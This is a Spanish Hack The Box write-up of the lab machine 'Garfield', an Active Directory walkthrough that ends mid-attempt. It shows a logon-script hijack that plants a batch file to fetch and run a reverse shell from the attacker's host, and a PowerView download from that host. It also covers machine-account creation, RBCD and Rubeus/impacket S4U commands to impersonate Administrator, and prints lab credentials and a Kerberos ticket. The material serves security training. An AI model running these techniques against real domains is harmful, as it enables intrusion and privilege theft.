@@ -1,0 +1,387 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Garfield - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Garfield, una máquina difícil de Hack The Box: scriptPath hijacking en un DC, RBCD contra un RODC, contraseñas cacheadas y un RODC Golden Ticket.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Garfield</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2026-06-01">1 de junio de 2026</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>38 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty hard">Hard</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Windows</span>
+                <span class="writeup-tag">Active Directory</span>
+                <span class="writeup-tag">RODC</span>
+                <span class="writeup-tag">RBCD</span>
+                <span class="writeup-tag">Golden Ticket</span>
+                <span class="writeup-tag">Kerberos</span>
+                <span class="writeup-tag">Ligolo</span>
+              </div>
+            </div>
+
+            <img
+              src="assets/images/writeups/garfield/garfield.png"
+              alt="Garfield"
+              class="machine-logo"
+            />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+          <p>As is common in real life pentests, you will start the Garfield box with credentials for the following account j.arbuckle / Th1sD4mnC4t!@1978</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/01.png" alt=" nmap -p53,88,135,139,389,445,464,593,636,2179,3268,3269,3389,5985,9389 -sCV -oN targette" width="1422" height="807" loading="lazy" decoding="async"></figure>
+          <p>Estamos en un DC</p>
+          <p>Veamos qué compartidos podemos revisar con estas credenciales</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/02.png" alt=" smbmap -H 10.129.13.29 -L -u 'j.arbuckle' -p 'Th1sD4mnC4t!@1978" width="759" height="108" loading="lazy" decoding="async"></figure>
+          <p>No nos muestra nada</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/03.png" alt=" smbclient -L 10.129.13.29 -U j.arbuckle" width="994" height="404" loading="lazy" decoding="async"></figure>
+          <p>Vamos a usar ldapdomaindump para enumerar el dominio</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/04.png" alt=" ldapdomaindump -u ‘'garfield.htb\j.arbuckle' -p '&lt;redacted&gt;' 10.129.13.29" width="1184" height="691" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/05.png" alt="oN name SAM Name Member of groups (Changed on lastLogon Flags pwdLastSet  SID descriptio" width="1919" height="412" loading="lazy" decoding="async"></figure>
+          <p>Ok somos IT support</p>
+          <p>Me interesa que exista una cuenta de KDC deshabilitada, interesante</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/06.png" alt="Kebigt" width="1406" height="45" loading="lazy" decoding="async"></figure>
+          <p>Interesate</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/07.png" alt="DCO1  DCO1§  DCOlgarfieldhtb  Windows Server 2019 Standard 10.0 (17763) 06/01/26 21:36" width="1919" height="181" loading="lazy" decoding="async"></figure>
+          <p>Madre mía, interesante, posible S4U2Self ahí coño</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/08.png" alt=" Operating System Service Pack OS Version " width="449" height="177" loading="lazy" decoding="async"></figure>
+          <p>Revisar vulnerabilidades por esas versiones</p>
+          <p>Vamos a realizar un kerberoasting</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/09.png" alt=" impacket-GetUserSPNs 'garfield.htb/j.arbuckle:Th1sD4mnC4t!@1978" width="701" height="152" loading="lazy" decoding="async"></figure>
+          <p>Nada, al parecer</p>
+          <p>Vamos a intentar con un Asreproasting</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/10.png" alt="- Kerberos SessionError: KDC_ERR_CLIENT_REVOKED(Clients credentials have been revoked)" width="1019" height="267" loading="lazy" decoding="async"></figure>
+          <p>Ok, entonces, estamos en la nada no?</p>
+          <p>Pues no</p>
+          <p>De alguna u otra forma debemos entrar</p>
+          <p>Vamos a correr bloodhound-python para ver qué encontramos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/11.png" alt=" bloodhound -python -c all -u 'j.arbuckle' -p '&lt;redacted&gt;' -ns 10.129.13.29 -dc DC" width="1460" height="142" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/12.png" alt="LWILSON_ADM@GARFIELD.HTB" width="684" height="367" loading="lazy" decoding="async"></figure>
+          <p>Interesante</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/13.png" alt="Captura 13." width="854" height="240" loading="lazy" decoding="async"></figure>
+          <p>El objetivo definitivamente es L.wilson</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/14.png" alt="RODCO1.GARFIELD H" width="1242" height="673" loading="lazy" decoding="async"></figure>
+          <p>Ok, Golden Ticket?</p>
+          <p>O</p>
+          <p>Debemos convertirnos en l.wilson sí o sí</p>
+          <p>Vamos a tratar de revisar los compartidos pero pidiendo un TGT</p>
+          <p>Modificamos el /etc/krb5.conf</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/15.png" alt="default_realm = GARFIELD.HTBS" width="581" height="366" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/16.png" alt="Default principal: j.arbuckle@GARFIELD.HTB" width="927" height="279" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/17.png" alt="SMB 10.129.13.29 445 DCO1 * Windows 10 / Server 2019 Build 17763 x64 (name:DCO1) (domain" width="1719" height="175" loading="lazy" decoding="async"></figure>
+          <p>El hecho de que haya signing nos hace olvidar el relay ;(</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/18.png" alt="SMB DCO1.garfield.htb 445 DCO1 * Windows 10 / Server 2019 Build 17763 x64 (name:DCO1) (d" width="1800" height="390" loading="lazy" decoding="async"></figure>
+          <p>Tendremos algo en el SYSVOL?</p>
+          <p>Vale la pena revisarlo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/19.png" alt=") smbclient //dc01.garfield.htb/SYSVOL --use-kerberos=required --no-pass" width="896" height="246" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/20.png" alt="9250815 blocks of size 4096. 988891 blocks available" width="924" height="236" loading="lazy" decoding="async"></figure>
+          <p>OOOOOOOOOOOOOOOOO</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/21.png" alt="wnic printer get Name,DeviceID,PortName,DriverName,Shared,Status /format:table" width="1059" height="416" loading="lazy" decoding="async"></figure>
+          <p>Algo me dice que debemos enumerar impresoras, tratar de agregar una que apunte a nuestra IP</p>
+          <p>Veamos si está activo el servicio con rpc</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/22.png" alt="rpcclient $ enumprinters" width="469" height="395" loading="lazy" decoding="async"></figure>
+          <p>El hecho de que no nos haya dado ningún error es signo de que el servicio sí está activo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/23.png" alt=") ldapsearch -x -H ldap://DCO1.GARFIELD.HTB -D 'GARFIELD\j.arbuckle' -W -b DC=GARFIELD,DC" width="1556" height="719" loading="lazy" decoding="async"></figure>
+          <p>Mm, podemos añadir 10 máquinas</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/24.png" alt=" nxc smb DCO1.garfield.htb --use-kcache -M coerce_plus" width="1705" height="272" loading="lazy" decoding="async"></figure>
+          <p>Ok, mmmmmmmmm</p>
+          <p>Pero tiene signing así que curioso</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/25.png" alt=" python dfscoerce.py -k -dc-ip 10.129.13.29 -d garfield.htb 10.10.15.138 DCO1.garfield.ht" width="1886" height="870" loading="lazy" decoding="async"></figure>
+          <p>A ver, sí podemos hacer coerción, ahora, de que ese hash esté en el rockyou, pues, al menos intentemos crackearlo</p>
+          <p>Pues nada</p>
+          <p>Pero en sí, podemos realizar coerción, lo único malo es el signing</p>
+          <p>Ok, hasta ahorita nada de nada</p>
+          <p>Siento que nos hace falta más enumeración, por lo que vamos a correr BloddyAD ya que este revisa a fondo los DACL</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/26.png" alt=" python bloodyAD.py -u j.arbuckle -p '&lt;redacted&gt;' -d garfield.htb --host 10.129.13" width="1293" height="315" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/27.png" alt="CN=Liz Wilson,CN=Users,DC=garfield,DC=htb" width="735" height="161" loading="lazy" decoding="async"></figure>
+          <p>ScriptPAth?</p>
+          <pre data-language=""><code>python bloodyAD.py -u j.arbuckle -p 'Th1sD4mnC4t!@1978' -d garfield.htb --host 10.129.13.29 get writable --detail</code></pre>
+          <p>Vamos a verificar que tiene actualmente</p>
+          <pre data-language=""><code>bloodyAD --host 10.129.13.29 -d garfield.htb -u 'j.arbuckle' -p 'Th1sD4mnC4t!@1978' get object 'CN=Liz Wilson,CN=Users,DC=garfield,DC=htb' --attr scriptPath</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/28.png" alt=" bloodyAD --host 10.129.13.29 -d garfield.htb -u 'j.arbuckle' -p 'Th1sD4mnC4t!@1978' get " width="1712" height="109" loading="lazy" decoding="async"></figure>
+          <p>Entonces, podemos tratar de escribir un script que se ejecute cada que el usuario inicie sesión</p>
+          <p>Primero vamos a verificar si sí podemos escribirle un script path haciendo que su script path apunte a nuestro smb</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/29.png" alt="dn: CN=Liz Wilson,CN=Users,DC=garfield,DC=htb" width="749" height="295" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/30.png" alt=" ldapmodify -x -H ldap://10.129.13.29 -D j.arbuckle@garfield.htb -w '&lt;redacted&gt;'" width="1401" height="168" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/31.png" alt="ldapsearch -x -H ldap://10.129.13.29 -D j.arbuckle@garfield.htb -w 'Th1sD4mnC4t!@1978' -" width="1587" height="491" loading="lazy" decoding="async"></figure>
+          <p>Ahí está</p>
+          <p>Pero no nos llega nada al responder</p>
+          <p>Por qué? Bueno, talvez no hemos de poder pedir script de logon que no se encuentren en la misma máquina, o los compartidos de la misma</p>
+          <p>Exacto, qué había en los compartidos de esta máquina?</p>
+          <p>Pues un script</p>
+          <p>Vamos a revisar</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/32.png" alt="SMB 10.129.13.29 445 DCO1 * Windows 10 / Server 2019 Build 17763 x64 (name:DCO1) (domain" width="1658" height="301" loading="lazy" decoding="async"></figure>
+          <p>Solo tenemo READ, pero a nivel de archivos será que podemos escribir?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/33.png" alt="smb: \garfield.htb\ cd scripts\" width="939" height="268" loading="lazy" decoding="async"></figure>
+          <p>Podemos tratar de crear uno nosotros que se llame así y ver si nos deja sustituirlo</p>
+          <p>Vamos a crear un .bat que nos llame a nuestro host, descargue y ejecute una reverse shell</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/34.png" alt="SQBFAFgAKABOAGUAdwA &lt;redacted&gt;" width="1919" height="275" loading="lazy" decoding="async"></figure>
+          <p>Este vamos a tratar de sustituirlo por el printerBat original</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/35.png" alt="putting file printerDetect.bat as \garfield.htb\scripts\printerDetect.bat (0.8 kb/s) (aver" width="1190" height="108" loading="lazy" decoding="async"></figure>
+          <p>Pues sí nos dejó</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/36.png" alt="smb: \garfield.htb\scripts\ allinfo printerDetect.bat" width="662" height="273" loading="lazy" decoding="async"></figure>
+          <p>Pues al parecer siempre pudimos modificarlo</p>
+          <p>Ahora, vamos modificar el scriptPath</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/37.png" alt=" bloodyAD -u j.arbuckle -p '&lt;redacted&gt;' -d garfield.htb --host 10.129.13.29 set ob" width="1523" height="139" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/38.png" alt="Copyright (C) 2015 Microsoft Corporation. All rights reserved." width="819" height="312" loading="lazy" decoding="async"></figure>
+          <p>Tenemos la reverse shell</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/39.png" alt="SMB NTLMv2-SSP Hash : L.wilson: :GARFIELD:b38: a233f15ff :&lt;redacted&gt;" width="1505" height="387" loading="lazy" decoding="async"></figure>
+          <p>Veamos si podemos crackear su hash NTLMv2</p>
+          <p>Recordemos que este usuario puede cambiarle la contraseña a l.wilsonadm</p>
+          <p>Ok, necesitamos importar powerView</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/40.png" alt="PS C:\Temp Invoke-WebRequest -Uri 'http://10.10.15.138/powerview.psl' -OutFile powerview." width="1005" height="132" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/41.png" alt="PS C:\Temp $UserPassword = ConvertTo-SecureString '&lt;redacted&gt;' -AsPlainText -Force" width="1072" height="170" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/42.png" alt="Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_f" width="919" height="424" loading="lazy" decoding="async"></figure>
+          <p>Ahora, este usuario puede cambiar la contraseña de RODC01, osea, de la cuenta máquina</p>
+          <p>Siendo esto posible, podríamos cambiarle la contraseña y tratar un S4U2SELF o cambiarle la contraseña al krbtgt este y tratar de obtener un golden ticket</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/43.png" alt="KRBTGT_8245@GARFIELD.HTB" width="1194" height="284" loading="lazy" decoding="async"></figure>
+          <p>Ok, vamos a intentar con el primero, el 8. S4U2self Computer Takeover</p>
+          <p>Perdón, hubo un missunderstanding, no podemos cambiarle la contraseña a la máquina sino a los usuarios que están dentro de ella</p>
+          <p>Entonces, vamos a cambiarle la contraseña a la cuenta de krbtgt</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/44.png" alt="KRBTGT_8245@GARFIELD.HTB" width="894" height="760" loading="lazy" decoding="async"></figure>
+          <p>Este es el path que debemos seguir</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/45.png" alt="This edge indicates the principal has the ability to modify several properties on the" width="961" height="320" loading="lazy" decoding="async"></figure>
+          <p>Osea, básicamente nos permite realizar un 10. Resource-Based Constrained Delegation</p>
+          <p>Entonces, primero debemos crear una cuenta máquina si no contamos con las credenciales de una cuenta con un SPN</p>
+          <p>Para poder añadir la máquina vamos a usar powermad</p>
+          <p>&lt;a href="https://github.com/kevin-robertson/powermad"&gt;Link&lt;/a&gt;</p>
+          <pre data-language=""><code>New-MachineAccount -MachineAccount attackersystem &lt;redacted&gt; $(ConvertTo-SecureString '&lt;redacted&gt;' -AsPlainText -Force)</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/46.png" alt="*Evil-WinRM* PS C:\Temp New-MachineAccount -MachineAccount attackersystem &lt;redacted&gt; $(Con" width="1582" height="135" loading="lazy" decoding="async"></figure>
+          <p>Vamos a obtener el SID  de la máquina recién creada</p>
+          <pre data-language=""><code>$ComputerSid = Get-DomainComputer attackersystem -Properties objectsid | Select -Expand objectsid</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/47.png" alt="*Evil-WinRM* PS C:\Temp $ComputerSid = Get-DomainComputer attackersystem -Properties obje" width="1306" height="119" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/48.png" alt="We now need to build a generic ACE with the attacker-added computer SID as the principal," width="1055" height="296" loading="lazy" decoding="async"></figure>
+          <pre data-language=""><code>$SD = New-Object Security.AccessControl.RawSecurityDescriptor -ArgumentList "O:BAD:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;$($ComputerSid))"
+$SDBytes = New-Object byte[] ($SD.BinaryLength)  
+$SD.GetBinaryForm($SDBytes, 0)</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/49.png" alt="*Evil-WinRM* PS C:\Temp $SD = New-Object Security.AccessControl.RawSecurityDescriptor -Ar" width="1712" height="128" loading="lazy" decoding="async"></figure>
+          <p>Ahora lo agregamos a la máquina donde tenemos el privilegio</p>
+          <pre data-language=""><code>Get-DomainComputer RODC01$ | Set-DomainObject -Set @{'msds-allowedtoactonbehalfofotheridentity'=$SDBytes}</code></pre>
+          <p>Ahora, necesitamos usar rubeus</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/50.png" alt="! /user:X and /domain:Y need to be supplied to calculate AES and DES hash types!" width="989" height="500" loading="lazy" decoding="async"></figure>
+          <p>Ese es el hash que debemos usar para pedir un TGS a RODC01</p>
+          <pre data-language=""><code>&lt;redacted&gt;</code></pre>
+          <pre data-language=""><code>.\Rubeus.exe s4u /user:attackersystem$ &lt;redacted&gt; /impersonateuser:administrator /msdsspn:cifs/RODC01.garfield.htb /ptt</code></pre>
+          <p>Nos faltaba de agregar el RBCD</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/51.png" alt=") rbcd.py -delegate-from 'attackersystem$' -delegate-to 'RODCO1$' -dc-ip 10.129.13.29 -act" width="1533" height="331" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/52.png" alt="*Evil-WinRM* PS C:\Temp C:\Temp\Rubeus.exe s4u /user:attackersystem$ /rc4:EF266C6B963C0BB" width="1919" height="179" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/53.png" alt="* Sending S4U2proxy request to domain controller fe80::ded4:66df:4420:77e%7:88" width="1919" height="493" loading="lazy" decoding="async"></figure>
+          <p>Tenemos el ticket</p>
+          <p>Pero debemos convertirlo en ccache</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/54.png" alt="INFO:root:Parsing kirbi file /home/lordvortex/Academy/HTB/Garfield/content/ticket.kirbi" width="1124" height="204" loading="lazy" decoding="async"></figure>
+          <p>Debíamos obtener un ticket para ldap en lugar que para CIFS</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/55.png" alt="GATCLOAH ) SUKENALDCUMIL LoV UL L ) £OL0NRL LOXTTIKEALLLS ) INCUUHIDZDEDT UG/ ¥V LLAIIM LL" width="1919" height="360" loading="lazy" decoding="async"></figure>
+          <p>Ok, por algo no nos quiere funcionar</p>
+          <p>Vamos a enumerar</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/56.png" alt="*Evil-WinRM* PS C:\Temp Get-ADComputer -Filter * -Properties PrincipalsAllowedToDelegateT" width="1919" height="211" loading="lazy" decoding="async"></figure>
+          <p>Vemos que sí podemos delegar en RODC01</p>
+          <p>Vamos a pedir el TGT</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/57.png" alt="*Evil-WinRM* PS C:\Temp .\Rubeus.exe asktgt /user:attackersystem /domain:garfield.htb /rc" width="1919" height="986" loading="lazy" decoding="async"></figure>
+          <pre data-language=""><code>doIFpjCCBaKgAwIBBaEDAgEWooIEtTCCBLFhggStMIIEqaADAgEFoQ4bDEdBUkZJRUxELkhUQqIhMB+gAwIBAqEYMBYbBmtyYnRndBsMZ2FyZmllbGQuaHRio4IEbTCCBGmgAwIBEqEDAgECooIEWwSCBFeMckGc5c15rx02a1261VUQKr8LQ1Vv9uNn8xbLzaJa5pXFcjDmP5+Ok8VudA6/HRPD+EmXXCzzgI0xsRP48hRzzQ1PFSqnluIp8tkxq4qZBYMfisPBOz/ZPhzvSlAuB0WgWU9ffUgDQfswbUQSEzYvA48ylVoV0nL+tXf4MZfYzWK9p+ts9SIf025XczO8GTdG+mI0hEZQ5nI8kTCg05OWUA6ki4F097ON5R0bQ3XhCetvLKilw5A2bUZpqSAJgAO2ISqropQnY9x08WoHpxh0zmNFJuJ4pUZfouwNo3UmZMqjc5AAld2KlyIgw+THSgyoTDelizfSqyMmN4kU/AYFIZNGPeW9Hd5B4rvtaYKaCGnNatRnRAPdUD+lygClBLs79N3Co3kOdMZ+kqr8leMnCVMmoiV9u0Vx70fl7vBA61cN0o5phpKF8nzsidpZGihcC0hDq15uyZwyUmWsjB8SQg2U+zJElY4jSLf9aa76pmiUCrNVIAp5AaSc7x8S7+MlytRbsa/qRxs/v/H0k+kxCDNrmc8xk4I9ZJpkV6KWq8LCT15H/42k1ggiq2S002Uj7Np4P2JKiy1wGkZHVXXmMu8mPgVLUOFom3fE+63belp9A6A3iGXGbalGBS5uLWMoWflFI5xJ8gXctLTbHkMkGtFokBXLOfnpoFpyNaCQXDAarLeEBltO9xwcNeeVFWdku0jzyzuQJz4RwpcQ/u2iZz3uxPu6UWPp9gOGAv0rAHfE7ZbBfMPrmTPXdb8NoX26hlAMJ4EQiQ6rVfBAqmcUJ27n47sRVDv5RIOPiNorhLd3ZriOWUMGf6DlFLajE0mRLsqM/9Gecm4Sep74v8I+rM3OTFmVM1Bx6kfS81ttTuVfi/S4jCs28bmyHYsSZBS7AIj6Z/+6U/SVYxuHFMurZac4NLDRVxrpffhOajeEi9z7WZm4BULtxOCuqm2BFT1wEDD01Q3ESKuQsyXvmB5zpeqbFMb8qfABAg2Q0rOxGJskKUY5c1fgGWSXeyvTZFu7xv7IUPcwmYSlUAXWhNH9n6RL5d/hDFKmIRTD25k8W85bbsEjwStwmSOxWiWHZZNEiz1yjo6hqQv5tt7QWpPR45/a2twqMJPTkK6T6NUg85tw4iW3+I5tlqJZSXCGukOORa4T2MYyAWpMwioq8DUx+wgrsdTgdEPfV+5PTrGKnyucScTQAKV6HtDmgRhaVK22Bf9UQGZiN1zaXsIYrC/UbjEgR+lJlryqQA2Y2lrFWYPhVOiuUqpTrSPmVbfDHtjepSFtaJsBtoBwVfKTVKKoM5xBl8tjOIgDMLPNIkHJlIhWRWDvUAOjS6ogeKhe9wmUqEdR5f/AkuFRj1/7XM1x3aNgegv3V2JkktkI2csY196/82+7nKbYUX8OPaTQ9y9TGWmyW1YnaDwLaK19n+vfpT4NKgbusxNWjZTvRjUBJPD8kL2/tjdWev/9J74c+a+PAfnSL9Sao4HcMIHZoAMCAQCigdEEgc59gcswgciggcUwgcIwgb+gGzAZoAMCARehEgQQeyTpH8RBepBqV6RNpcrKU6EOGwxHQVJGSUVMRC5IVEKiGzAZoAMCAQGhEjAQGw5hdHRhY2tlcnN5c3RlbaMHAwUAQOEAAKURGA8yMDI2MDYwMzAwNTQzOVqmERgPMjAyNjA2MDMxMDU0MzlapxEYDzIwMjYwNjEwMDA1NDM5WqgOGwxHQVJGSUVMRC5IVEKpITAfoAMCAQKhGDAWGwZrcmJ0Z3QbDGdhcmZpZWxkLmh0Yg==</code></pre>
+          <p>Vamos a pedir el TGS</p>
+          <pre data-language=""><code>.\Rubeus.exe s4u /user:RODC01$ /impersonateuser:Administrator /msdsspn:cifs/RODC01 /ticket: /nowrap</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/58.png" alt="£3137x06E0GWXHQVIGSUVMRCSIVEK 16jAYOAMCAQQhETAPGW1BZG1pbml 2dHIhdGIyowcDBQBAOQAAPREYDZ TwM" width="1919" height="509" loading="lazy" decoding="async"></figure>
+          <p>Vamos a hacer un ptt</p>
+          <pre data-language=""><code>.\Rubeus.exe createnetonly /program:C:\Windows\System32\cmd.exe /domain:GARFIELD.HTB /username:Administrator /password:FakePass /ticket:</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/59.png" alt="&lt;redacted&gt; IPuxEOKIHGKhRCsofUs/T7" width="1919" height="828" loading="lazy" decoding="async"></figure>
+          <p>Vamos a tratar de hacerlo desde linux</p>
+          <p>Entonces, teniendo el tgt de attackersystem</p>
+          <p>Pedimos el tgs impersonando a Administrator</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/60.png" alt=" impacket-getST -spn 'cifs/RODCO1.garfield.htb' -impersonate Administrator -k -no-pass -d" width="1636" height="508" loading="lazy" decoding="async"></figure>
+          <p>Pues, sí, la respuesta estaba en nuestra cara todo este tiempo</p>
+          <p>NO TENEMOS CONEXIÓN A RODC01, justamente porque es una máquina virtual dentro de DC01</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/61.png" alt="Pinging RODCO1.garfield.htb 192.168.100.2 with 32 bytes of data:" width="853" height="314" loading="lazy" decoding="async"></figure>
+          <p>Entonces, vamos a crear una interfaz para usar con ligolo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/62.png" alt="» ip tuntap add user $USER mode tun ligolo" width="499" height="42" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/63.png" alt="@) B=/home/lordvortex/Academy/HTB/Garfield/content  &amp; D v" width="787" height="165" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/64.png" alt="ERRO0008 Certificate cache error: acme/autocert: certificate cache miss, returning a new" width="1718" height="1008" loading="lazy" decoding="async"></figure>
+          <p>Veamos si podemos alcanzar a la máquina 192.168.100.2</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/65.png" alt="1 packets transmitted, 1 received, 0% packet loss, time Oms" width="888" height="244" loading="lazy" decoding="async"></figure>
+          <p>Es una máquina Linux?</p>
+          <p>Vamos a realizarle un pequeño escaneo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/66.png" alt="Host discovery disabled (-Pn). All addresses will be marked 'up' and scan times may be slo" width="1276" height="729" loading="lazy" decoding="async"></figure>
+          <p>Entonces, debemos hacer los cambios usando rpc-samr</p>
+          <p>Vamos a tratar de hacerlo desde linux esta vez</p>
+          <pre data-language=""><code>impacket-addcomputer -computer-name 'FAKE01$' -computer-pass '&lt;redacted&gt;' -dc-ip 10.129.15.156 'garfield.htb/j.arbuckle:Th1sD4mnC4t!@1978'</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/67.png" alt=") impacket-addcomputer -computer-name 'FAKEQ1$' -computer-pass '&lt;redacted&gt;' -dc-ip 10.129" width="1552" height="231" loading="lazy" decoding="async"></figure>
+          <pre data-language=""><code>impacket-rbcd -delegate-to 'RODC01$' -delegate-from 'FAKE01$' -dc-ip 10.129.15.156 -action write 'garfield.htb/l.wilson_adm:Password123!'</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/68.png" alt=") impacket-rbcd -delegate-to 'RODCO1$' -delegate-from 'FAKE01$' -dc-ip 10.129.15.156 -acti" width="1522" height="264" loading="lazy" decoding="async"></figure>
+          <pre data-language=""><code>impacket-getST -spn cifs/RODC01.garfield.htb -impersonate Administrator -dc-ip 10.129.15.156 'garfield.htb/FAKE02$:Password123'</code></pre>
+          <p>Al tratar de obtener el tgt para administrador con el S4U2Self no nos deja con las credenciales en plano, vamos a tratar con un TGT</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/69.png" alt="Impacket v0.14.0.dev0+20251204.163933.2347bd3f - Copyright Fortra, LLC and its affiliated " width="1292" height="205" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/70.png" alt="Impacket v0.14.0.dev0+20251204.163933.2347bd3f - Copyright Fortra, LLC and its affiliated " width="1065" height="425" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/71.png" alt=" impacket-getST -spn 'cifs/RODCO1.garfield.htb' -impersonate Administrator -k -no-pass -d" width="1417" height="216" loading="lazy" decoding="async"></figure>
+          <p>Veamos si podemos usar este ticket para entrar en RODC01</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/72.png" alt="Impacket v0.14.0.dev0+20251204.163933.2347bd3f - Copyright Fortra, LLC and its affiliated " width="1267" height="352" loading="lazy" decoding="async"></figure>
+          <p>Falló, pero al menos obtuvimos el hash del Administrador</p>
+          <p>No nos funciona con ese hash, bueno</p>
+          <p>Vamos a tratar de cambiarle la contraseña al krbtgt_8245</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/73.png" alt="- Some &lt;redacted&gt; update rule has been violated. For example, the &lt;redacted&gt; history policy " width="1919" height="289" loading="lazy" decoding="async"></figure>
+          <p>Lo bueno es que ahora ya no nos sale el error de la conexión</p>
